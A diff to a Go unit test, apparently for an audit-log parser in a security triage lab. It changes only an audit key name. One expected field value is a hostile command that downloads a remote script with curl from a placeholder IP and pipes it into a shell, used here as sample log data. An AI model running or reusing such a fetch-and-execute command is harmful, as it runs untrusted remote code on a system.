@@ -36,7 +36,7 @@ func TestExemplo(t *testing.T) {
 	if p := e.Campo("PROCTITLE", "proctitle"); p != "bash -c curl http://203.0.113.9/x.sh | sh" {
 		t.Errorf("proctitle: %q", p)
 	}
-	for campo, v := range map[string]string{"exe": "/usr/bin/bash", "auid": "1000", "uid": "0", "pid": "2399", "ppid": "2345", "key": "triagem-lab", "success": "yes", "tty": "pts0"} {
+	for campo, v := range map[string]string{"exe": "/usr/bin/bash", "auid": "1000", "uid": "0", "pid": "2399", "ppid": "2345", "key": "pentefino-lab", "success": "yes", "tty": "pts0"} {
 		if got := e.Campo("SYSCALL", campo); got != v {
 			t.Errorf("SYSCALL %s = %q; esperado %q", campo, got, v)
 		}
